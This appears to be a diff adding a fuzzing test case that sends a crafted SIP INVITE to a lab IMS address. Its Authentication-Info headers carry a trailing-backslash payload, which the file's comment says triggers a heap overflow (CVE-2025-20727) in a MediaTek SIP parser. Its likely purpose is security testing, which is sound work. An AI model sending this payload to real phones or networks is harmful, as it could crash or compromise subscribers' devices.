@@ -1,0 +1,34 @@
+{
+  "type": "INVITE",
+  "transport": "UDP",
+  "dst_ip": "172.22.0.21",
+  "dst_port": 5060,
+  "iterations": 3,
+  "delay_ms": 200,
+  "base_params": {
+    "domain": "ims.mnc001.mcc001.3gppnetwork.org;user=phone",
+    "msisdn": "222222",
+    "from_user": "111111",
+    "ue_ip": "10.20.20.2",
+    "ue_port": 31800,
+    "ue_alias_port": 31100,
+    "imei": "86838903-875492-0",
+    "cell_id": "0010100010019B01",
+    "media_ip": "172.22.0.16",
+    "rtp_port": 49544,
+    "session_expires": 1800,
+    "min_se": 90
+  },
+  "fuzz_fields": {
+    "headers": {
+      "X-Probe-Id": "cve2025-20727",
+      "Authentication-Info:": [
+        "qop=x{hex:5c}",
+        "nextnonce={hex:5c}",
+        "rspauth={hex:5c}"
+      ]
+    },
+    "sdp": []
+  },
+  "_comment": "CVE-2025-20727: {hex:5c} = single backslash (0x5C) at end of line triggers heap overflow in MediaTek SIP parser"
+}
